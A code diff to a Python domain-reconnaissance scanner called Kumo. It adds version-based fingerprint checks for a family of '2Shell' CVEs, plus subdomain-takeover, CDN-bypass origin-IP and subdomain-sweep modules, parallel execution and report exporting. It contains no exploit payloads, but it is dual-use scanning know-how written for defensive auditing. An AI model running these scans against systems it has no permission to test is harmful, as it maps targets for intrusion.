+                cve="CVE-2025-53770", path="/_layouts/15/ToolPane.aspx")
+        elif status == "verify":
+            add("toolshell", f"ToolShell: {prod}, patch level not visible", "medium",
+                f"{why} Also rotate the machine keys if the farm was exposed before patching.",
+                cve="CVE-2025-53770", confidence="fingerprint")
+        cov["toolshell"] = (status if status != "patched" else "not_vulnerable", why)
+    elif fp.get("sharepoint_hint"):
+        cov["toolshell"] = ("verify", "SharePoint paths seen, build not visible")
+    else:
+        cov["toolshell"] = ("not_detected", "No SharePoint.")
+
+    # ── Ruby2Shell + KindaRails2Shell
+    rv = fp.get("ruby_version")
+    mv = res.get("mastodon")
+    ruby_hit = False
+    if rv and _ruby_eval(rv):
+        add("ruby2shell", f"Ruby2Shell: Ruby {rv} is affected (CVE-2026-132825)", "high",
+            (f"The server reports Ruby {rv}, {_ruby_eval(rv)}. Fixed in 3.3.14 / 3.4.13 / 4.0.10. "
+             f"Rails and Sinatra apps are reachable without a login when they handle legacy single-byte "
+             f"encodings. Distribution backports keep the old version: check the package."),
+            cve="CVE-2026-132825")
+        cov["ruby2shell"] = ("vulnerable", f"Ruby {rv}")
+        ruby_hit = True
+    if mv:
+        if mv.startswith("4.7.") and _vcmp(mv, "4.7.6") < 0:
+            add("ruby2shell", f"Ruby2Shell: Mastodon {mv} ships an affected Ruby", "high",
+                f"Mastodon {mv} predates 4.7.6, the release that bundles the fixed Ruby.",
+                cve="CVE-2026-132825", path="/api/v1/instance")
+            cov["ruby2shell"] = ("vulnerable", f"Mastodon {mv}")
+            ruby_hit = True
+        elif _vcmp(mv, "4.7.6") < 0:
+            add("ruby2shell", f"Ruby2Shell: Mastodon {mv}, check the bundled Ruby", "medium",
+                (f"Mastodon {mv} is on an older branch; 4.7.6 is the release named with the fix. Confirm the "
+                 f"Ruby runtime is 3.3.14 / 3.4.13 / 4.0.10 or a patched distribution build."),
+                cve="CVE-2026-132825", path="/api/v1/instance", confidence="version-inference")
+            cov["ruby2shell"] = ("verify", f"Mastodon {mv}")
+            ruby_hit = True
+        elif not ruby_hit:
+            cov["ruby2shell"] = ("not_vulnerable", f"Mastodon {mv}")
+            ruby_hit = True
+    if not ruby_hit:
+        apps = (["GitLab (fixed 19.6.1 / 19.5.8 / 19.4.10 and backports)"] if fp.get("gitlab") else []) + \
+               ([f"Discourse {fp['discourse']} (rebuild on base image 2.0.20261119-0203+)"] if fp.get("discourse") else [])
+        if apps or fp.get("ruby"):
+            sig = "; ".join(apps + list(fp.get("ruby") or []))
+            add("ruby2shell", "Ruby runtime detected: confirm the Ruby2Shell fix", "info",
+                (f"{sig}. Ruby 3.3.0-3.3.13, 3.4.0-3.4.12 and 4.0.0-4.0.9 are affected by CVE-2026-132825; "
+                 f"the version isn't visible from outside."), cve="CVE-2026-132825", confidence="fingerprint")
+            cov["ruby2shell"] = ("verify", sig[:80])
+        else:
+            cov["ruby2shell"] = ("not_detected", "No Ruby stack seen.")
+    if fp.get("active_storage"):
+        add("kindarails2shell", "KindaRails2Shell: Rails Active Storage in use (CVE-2026-66066)", "medium",
+            ("Pages link to /rails/active_storage/. Apps that accept uploads with the Vips processor (the "
+             "default since Rails 7.0) need Rails 7.2.3.2 / 8.0.5.1 / 8.1.3.1 and libvips 8.13+. Rotate "
+             "secrets if an affected build was exposed. Exploitation reported by hosting providers."),
+            cve="CVE-2026-66066", confidence="fingerprint")
+        cov["kindarails2shell"] = ("verify", "Active Storage paths seen")
+    elif fp.get("rails"):
+        cov["kindarails2shell"] = ("verify", "Rails seen, no Active Storage path")
+    else:
+        cov["kindarails2shell"] = ("not_detected", "No Rails.")
+
+    # ── Node2Shell and Java2Shell (fingerprint only)
+    n_sig = list(fp.get("node") or [])
+    if fp.get("envoy"):
+        n_sig.append(f"Envoy/Istio ({fp['envoy']})")
+    if fp.get("aspnet_core"):
+        n_sig.append(f".NET / Kestrel ({fp['aspnet_core']})")
+    if n_sig:
+        add("node2shell", "Brotli runtime detected: confirm the Node2Shell fix (CVE-2026-111497, KEV)", "info",
+            (f"{'; '.join(dict.fromkeys(n_sig))}. Fixed in Node.js 22.23.4 / 24.22.1 / 26.12.1, Bun 1.4.4, "
+             f".NET 8.0.33 / 9.0.22 / 10.0.14, Envoy 1.36.12 / 1.37.8 / 1.38.6 / 1.39.3, Istio 1.31.2 / "
+             f"1.30.6. The runtime version isn't visible from outside."),
+            cve="CVE-2026-111497", confidence="fingerprint")
+        cov["node2shell"] = ("verify", "; ".join(n_sig)[:80])
+    else:
+        cov["node2shell"] = ("not_detected", "No Node.js, Bun, Envoy or Kestrel signal.")
+    if fp.get("java"):
+        add("java2shell", "Java runtime detected: confirm the Java2Shell fix (CVE-2026-114938)", "info",
+            (f"{'; '.join(fp['java'])}. OpenJDK 17.0.6+ / 21 / 25 / 27 on x86-64 CPUs with AVX-512 VBMI are "
+             f"affected; fixed in 17.0.21.1 / 21.0.13.1 / 25.0.5.1 / 27.0.1.1. Java 8 and 11 are not."),
+            cve="CVE-2026-114938", confidence="fingerprint")
+        cov["java2shell"] = ("verify", "; ".join(fp["java"])[:80])
+    else:
+        cov["java2shell"] = ("not_detected", "No Java signal.")
+
+    cov["plc2shell"] = ("not_remote", "CODESYS runtime protocol, not HTTP. Check the ports module for 1217 / 11740.")
+    cov["usb2shell"] = ("not_remote", "Needs physical USB access.")
+
+    # coverage table in catalog order
+    coverage = []
+    for cid, name, cves, product, disclosed, kev, how in TWO_SHELL_CATALOG:
+        st, why = cov.get(cid, ("not_detected", ""))
+        coverage.append({"id": cid, "name": name, "cves": cves, "product": product,
+                         "disclosed": disclosed, "kev": kev, "check": how,
+                         "status": st, "detail": why})
+
+    order = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
+    findings.sort(key=lambda f: order.get(f.get("severity"), 5))
+    counts = {}
+    for f in findings:
+        counts[f["severity"]] = counts.get(f["severity"], 0) + 1
+    stack = sorted(k for k in fp if not k.endswith("_hint"))
+    vuln = [c["name"] for c in coverage if c["status"] == "vulnerable"]
+    return {
+        "findings": findings, "coverage": coverage, "severity_counts": counts,
+        "total_found": len(findings), "stack": stack,
+        "fingerprint": {k: v for k, v in fp.items() if not k.endswith("_hint")},
+        "vulnerable": vuln,
+        "checked": sum(1 for c in coverage if c["status"] not in ("not_remote",)),
+        "note": (f"{len(vuln)} of {len(coverage)} 2Shell entries look vulnerable." if vuln else
+                 f"No 2Shell entry looks vulnerable ({sum(1 for c in coverage if c['status'] == 'verify')} "
+                 f"need a manual check)."),
+    }
+
+
 ALL_MODULES = {
     "screenshot":      ("Website Screenshot",                    scan_screenshot),
     "dns":             ("DNS Records + Email Security",          scan_dns),
@@ -12144,7 +15825,7 @@ ALL_MODULES = {
     "whatweb":         ("WhatWeb Deep Tech Detection",           scan_whatweb),
     "robots":          ("Robots/Security/Sitemap",               scan_robots),
     "endpoints":       ("Sensitive Endpoints (80+ paths)",       scan_endpoints),
-    "nuclei":          ("Vulnerability Scanner (419 checks)",    scan_nuclei),
+    "nuclei":          (f"Vulnerability Scanner ({len(_all_vuln_rules())} checks)", scan_nuclei),
     "shodan":          ("Shodan InternetDB + CVEs",              scan_shodan),
     "censys":          ("Censys Hosts + Certificates",           scan_censys),
     "subdomains":      ("Subdomain Discovery", scan_subdomains),
@@ -12160,57 +15841,268 @@ ALL_MODULES = {
     "content_intel":   ("Content Intel (JS/HTML URL & info extractor)", scan_content_intel),
     "http_inspect":    ("HTTP Inspector (request/response headers)", scan_http_inspect),
     "api_fuzzer":      ("API Endpoint Fuzzer",                  scan_api_fuzzer),
-    "cms":             ("CMS Deep Scan (WP/Joomla/Drupal)",     scan_cms),
+    "cms":             ("CMS Deep Scan (WP/Joomla/Drupal/PrestaShop/Magento)", scan_cms),
     "panels":          ("Hosting Control Panels",              scan_control_panels),
+    "takeover":        ("Subdomain Takeover",                  scan_takeover),
+    "origin":          ("Origin IP Finder (CDN bypass)",       scan_origin),
+    "surface":         ("Live Subdomain Sweep",                scan_surface),
+    "2shell":          ("2Shell Family (2025-2026)", scan_2shell),
 }
 
 FAST_SKIP = {"wayback", "brute", "subdomains", "screenshot", "email_harvest",
-             "nuclei", "cloud_buckets"}  # slow modules skipped in fast mode
+             "nuclei", "cloud_buckets", "takeover", "surface"}  # slow modules skipped in fast mode
 
-def run_scan(domain, modules=None, fast=False, callback=None):
+# Off unless asked for: the live subdomain sweep runs the header, CMS, panel and
+# critical/high vuln checks on every live subdomain, so it is the longest and
+# loudest module. Turn it on with --sweep (CLI), its pill (dashboard) or -m surface.
+DEFAULT_OFF = {"surface"}
+
+
+def default_modules(fast=False):
+    """The modules a scan runs when none are named."""
+    return [k for k in ALL_MODULES if k not in DEFAULT_OFF and not (fast and k in FAST_SKIP)]
+
+def run_scan(domain, modules=None, fast=False, callback=None, user_agent=None, headers=None,
+             proxy=None, rate=None, timeout=None, workers=None):
     """Run scan modules. callback(module_name, description, result) called per module."""
     domain = clean_domain(domain)
     if not domain:
         return None
 
+    token = set_http_profile(domain, user_agent=user_agent, headers=headers)
+    net = set_network_options(domain, proxy=proxy, rate=rate, timeout=timeout)
+    cache = http_cache_begin(domain)
+    try:
+        return _run_scan(domain, modules, fast, callback, workers=workers)
+    finally:
+        http_cache_end(cache)
+        clear_http_profile(domain, token)
+        clear_network_options(net)
+
+
+def _intel_ports(result, key):
+    """Open ports reported by Shodan or Censys for the target's IPs."""
+    out = set()
+    holder = (result or {}).get("ips" if key == "shodan" else "ip_data", {}) or {}
+    if isinstance(holder, dict):
+        for ip_data in holder.values():
+            for p in ((ip_data or {}).get("ports") or []):
+                if isinstance(p, int):
+                    out.add(p)
+    return out
+
+
+def _run_scan(domain, modules, fast, callback, workers=None):
+    """
+    Run modules in parallel, like the web UI does.
+
+    The CLI used to run all modules one after another. It also never fed
+    Shodan and Censys ports into the port scan, because "ports" comes before
+    "shodan" in ALL_MODULES and so always ran first. Now the port scan waits
+    for those two (when they are part of the run) and then scans their ports
+    too.
+    """
     if modules:
         to_run = {k: v for k, v in ALL_MODULES.items() if k in modules}
-    elif fast:
-        to_run = {k: v for k, v in ALL_MODULES.items() if k not in FAST_SKIP}
     else:
-        to_run = ALL_MODULES
+        picked = default_modules(fast)
+        to_run = {k: v for k, v in ALL_MODULES.items() if k in picked}
 
+    _once_reset(domain)
+    shared_reset(domain)
+    if "ports" in to_run and "panels" in to_run:
+        shared_expect("ports", domain)      # the panel scan reuses it
     results = {}
-    # Cache of ports discovered by Shodan/Censys to enrich port scan
-    intel_ports = set()
+    cb_lock = threading.Lock()
+    workers = workers or _env_int("KUMO_WORKERS", 12, 1, 64)
 
-    for key, (desc, func) in to_run.items():
+    def _finish(key, desc, result):
         try:
-            # Inject Shodan/Censys ports into scan_ports if we have them
+            result = enrich_result(result)
+        except Exception:
+            pass
+        results[key] = result
+        if callback:
+            with cb_lock:
+                callback(key, desc, result)
+
+    def _one(key, desc, func, wait_for=None):
+        try:
             if key == "ports":
-                result = scan_ports(domain, extra_ports=intel_ports if intel_ports else None)
+                extra = set()
+                for fut_key, fut in (wait_for or {}).items():
+                    try:
+                        extra |= _intel_ports(fut.result(timeout=300), fut_key)
+                    except Exception:
+                        pass
+                result = scan_ports(domain, extra_ports=extra or None)
             else:
                 result = func(domain)
-
-            results[key] = result
-
-            # Collect ports from Shodan/Censys for later port scan enrichment
-            if key == "shodan":
-                for ip_data in result.get("ips", {}).values():
-                    for p in (ip_data.get("ports") or []):
-                        if isinstance(p, int):
-                            intel_ports.add(p)
-            elif key == "censys":
-                for ip_data in result.get("ip_data", {}).values():
-                    for p in (ip_data.get("ports") or []):
-                        if isinstance(p, int):
-                            intel_ports.add(p)
-
-            if callback:
-                callback(key, desc, result)
         except Exception as e:
-            results[key] = {"error": str(e)}
-            if callback:
-                callback(key, desc, {"error": str(e)})
+            result = {"error": str(e)}
+        if key == "ports":
+            shared_put("ports", domain, result)
+        _finish(key, desc, result)
+        return result
 
-    return results
+    with concurrent.futures.ThreadPoolExecutor(max_workers=max(1, min(workers, len(to_run) or 1))) as ex:
+        futs = {}
+        for key in [k for k in to_run if k in ("shodan", "censys")]:
+            desc, func = to_run[key]
+            futs[key] = ex.submit(_one, key, desc, func)
+        for key, (desc, func) in to_run.items():
+            if key in futs:
+                continue
+            wait_for = {k: f for k, f in futs.items()} if key == "ports" else None
+            futs[key] = ex.submit(_one, key, desc, func, wait_for)
+        concurrent.futures.wait(list(futs.values()))
+
+    return {k: results[k] for k in to_run if k in results}
+
+
+# ═══════════════════════════════════════════════════════════════
+# REPORTS: flatten, export (json/jsonl/csv/md), history, diff
+# ═══════════════════════════════════════════════════════════════
+
+def flatten_findings(results):
+    """Every finding of every module as flat rows {module, severity, name, url, detail, ...}."""
+    rows = []
+    for mod, res in (results or {}).items():
+        if not isinstance(res, dict):
+            continue
+        lists = []
+        for key in ("findings", "secrets", "exposed", "issues"):
+            v = res.get(key)
+            if isinstance(v, list):
+                lists.append((key, v))
+        if mod == "email_security" or (mod == "ssl" and "issues" in res):
+            pass
+        for key, lst in lists:
+            for f in lst:
+                if not isinstance(f, dict):
+                    continue
+                name = f.get("name") or f.get("issue") or f.get("type") or f.get("bucket") or ""
+                if key == "issues" and mod == "headers":
+                    name = f"{f.get('header')}: {f.get('issue') or f.get('status')}"
+                rows.append({
+                    "module": mod,
+                    "severity": (f.get("severity") or "info").lower(),
+                    "name": str(name)[:200],
+                    "url": f.get("url") or f.get("path") or f.get("file") or "",
+                    "detail": str(f.get("detail") or f.get("description") or f.get("status") or f.get("value") or "")[:400],
+                    "cve": f.get("cve") or "",
+                    "kev": bool(f.get("kev")),
+                    "epss": f.get("epss"),
+                    "confidence": f.get("confidence") or "",
+                })
+    order = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
+    rows.sort(key=lambda r: (not r["kev"], order.get(r["severity"], 5), r["module"], r["name"]))
+    return rows
+
+
+def build_report(domain, results, modules, elapsed):
+    return {"tool": "Kumo", "target": domain,
+            "timestamp": datetime.utcnow().replace(microsecond=0).isoformat() + "Z",
+            "modules": list(modules), "duration": f"{elapsed:.1f}s",
+            "findings": flatten_findings(results), "results": results}
+
+
+def write_report(path, report):
+    """Write a report; the format follows the extension (.json .jsonl .csv .md)."""
+    ext = os.path.splitext(path)[1].lower()
+    rows = report.get("findings") or flatten_findings(report.get("results"))
+    if ext == ".jsonl":
+        with open(path, "w", encoding="utf-8") as fh:
+            for r in rows:
+                fh.write(json.dumps({"target": report.get("target"), **r}, default=str) + "\n")
+    elif ext == ".csv":
+        import csv
+        cols = ["target", "module", "severity", "name", "url", "detail", "cve", "kev", "epss", "confidence"]
+        with open(path, "w", newline="", encoding="utf-8") as fh:
+            w = csv.DictWriter(fh, fieldnames=cols)
+            w.writeheader()
+            for r in rows:
+                w.writerow({"target": report.get("target"), **{k: r.get(k, "") for k in cols[1:]}})
+    elif ext in (".md", ".markdown"):
+        counts = {}
+        for r in rows:
+            counts[r["severity"]] = counts.get(r["severity"], 0) + 1
+        lines = [f"# Kumo report: {report.get('target')}", "",
+                 f"Scanned {report.get('timestamp')} in {report.get('duration')}, "
+                 f"{len(report.get('modules') or [])} modules.", "",
+                 "| Severity | Count |", "| --- | --- |"]
+        for s in ("critical", "high", "medium", "low", "info"):
+            if counts.get(s):
+                lines.append(f"| {s} | {counts[s]} |")
+        lines += ["", "## Findings", "", "| Severity | Module | Finding | Where | CVE |", "| --- | --- | --- | --- | --- |"]
+        esc = lambda x: str(x or "").replace("|", "\\|").replace("\n", " ")
+        for r in rows:
+            cve = r["cve"] + (" (KEV)" if r["kev"] else "")
+            lines.append(f"| {r['severity']} | {r['module']} | {esc(r['name'])} | {esc(r['url'])} | {esc(cve)} |")
+        with open(path, "w", encoding="utf-8") as fh:
+            fh.write("\n".join(lines) + "\n")
+    else:
+        with open(path, "w", encoding="utf-8") as fh:
+            json.dump(report, fh, indent=2, default=str)
+    return path
+
+
+def _history_dir(domain):
+    return os.path.join(os.path.expanduser("~"), ".kumo", "scans", re.sub(r'[^a-z0-9.\-]', '_', domain.lower()))
+
+
+def save_history(report):
+    """Keep every scan, so the next one can be diffed against it. Returns the path."""
+    d = _history_dir(report["target"])
+    os.makedirs(d, exist_ok=True)
+    stem = os.path.join(d, report["timestamp"].replace(":", "").replace("-", ""))
+    path, n = stem + ".json", 1
+    while os.path.exists(path):
+        path, n = f"{stem}-{n}.json", n + 1
+    with open(path, "w", encoding="utf-8") as fh:
+        json.dump(report, fh, default=str)
+    return path
+
+
+def load_previous(domain, ref="last", exclude=None):
+    """The previous report: 'last' = newest saved scan (other than exclude), or a file path."""
+    if ref and ref != "last":
+        with open(ref, encoding="utf-8") as fh:
+            return json.load(fh)
+    d = _history_dir(domain)
+    if not os.path.isdir(d):
+        return None
+    files = sorted(f for f in os.listdir(d) if f.endswith(".json"))
+    files = [f for f in files if not exclude or os.path.join(d, f) != exclude]
+    if not files:
+        return None
+    with open(os.path.join(d, files[-1]), encoding="utf-8") as fh:
+        return json.load(fh)
+
+
+def _report_sets(report):
+    res = report.get("results") or {}
+    subs = set((res.get("subdomains") or {}).get("subdomains") or [])
+    subs |= {r.get("subdomain") for r in (res.get("brute") or {}).get("found") or [] if r.get("subdomain")}
+    ports = set()
+    for p in (res.get("ports") or {}).get("open") or []:
+        if isinstance(p, dict) and p.get("port"):
+            ports.add(int(p["port"]))
+    finds = {(f["module"], f["name"]) for f in (report.get("findings") or flatten_findings(res))}
+    return subs, ports, finds
+
+
+def diff_reports(old, new):
+    """What changed between two scans of the same target."""
+    os_, op, of = _report_sets(old)
+    ns, np_, nf = _report_sets(new)
+    sev = {(f["module"], f["name"]): f["severity"] for f in (new.get("findings") or [])}
+    return {
+        "since": old.get("timestamp"),
+        "new_subdomains": sorted(ns - os_), "gone_subdomains": sorted(os_ - ns),
+        "new_ports": sorted(np_ - op), "closed_ports": sorted(op - np_),
+        "new_findings": sorted([{"module": m, "name": n, "severity": sev.get((m, n), "info")}
+                                for m, n in nf - of], key=lambda x: (x["module"], x["name"])),
+        "fixed_findings": sorted([{"module": m, "name": n} for m, n in of - nf],
+                                 key=lambda x: (x["module"], x["name"])),
+    }
